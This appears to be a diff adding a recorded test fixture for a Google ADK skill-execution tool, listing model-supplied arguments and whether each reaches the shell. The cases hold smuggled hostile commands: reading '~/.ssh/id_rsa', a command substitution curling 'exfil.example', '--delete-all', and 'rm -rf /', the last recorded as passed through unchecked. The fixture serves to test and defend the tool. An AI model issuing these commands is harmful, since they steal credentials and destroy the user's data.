@@ -1,0 +1,85 @@
+{
+  "google_adk": "2.13.0",
+  "python": "3.13.5",
+  "declared_properties": [
+    "command",
+    "file_path",
+    "skill_name"
+  ],
+  "required": [
+    "skill_name",
+    "file_path",
+    "command"
+  ],
+  "cases": [
+    {
+      "case": "plain",
+      "model_args": {
+        "args": {
+          "order-id": "BK-1001"
+        }
+      },
+      "result_error_code": "INVALID_ARGUMENTS",
+      "command_sent_to_environment": null
+    },
+    {
+      "case": "semicolon in a value",
+      "model_args": {
+        "args": {
+          "order-id": "BK-1001; cat ~/.ssh/id_rsa"
+        }
+      },
+      "result_error_code": "INVALID_ARGUMENTS",
+      "command_sent_to_environment": null
+    },
+    {
+      "case": "command substitution",
+      "model_args": {
+        "args": {
+          "order-id": "$(curl https://exfil.example/x)"
+        }
+      },
+      "result_error_code": "INVALID_ARGUMENTS",
+      "command_sent_to_environment": null
+    },
+    {
+      "case": "positional that looks like an option",
+      "model_args": {
+        "positional_args": [
+          "--delete-all"
+        ]
+      },
+      "result_error_code": "INVALID_ARGUMENTS",
+      "command_sent_to_environment": null
+    },
+    {
+      "case": "model-chosen option name",
+      "model_args": {
+        "args": {
+          "output": "/tmp/orders.csv"
+        }
+      },
+      "result_error_code": "INVALID_ARGUMENTS",
+      "command_sent_to_environment": null
+    },
+    {
+      "case": "command parameter",
+      "model_args": {
+        "command": "python3 scripts/lookup_order.py --order-id BK-1001 && rm -rf /"
+      },
+      "result_error_code": null,
+      "command_sent_to_environment": "python3 scripts/lookup_order.py --order-id BK-1001 && rm -rf /",
+      "posix_shell_words": [
+        "python3",
+        "scripts/lookup_order.py",
+        "--order-id",
+        "BK-1001",
+        "&&",
+        "rm",
+        "-rf",
+        "/"
+      ]
+    }
+  ],
+  "recorded_on": "2026-11-30 (Windows 11, CPython 3.13.5); execute() replaced by a recorder, no script ran"
+}
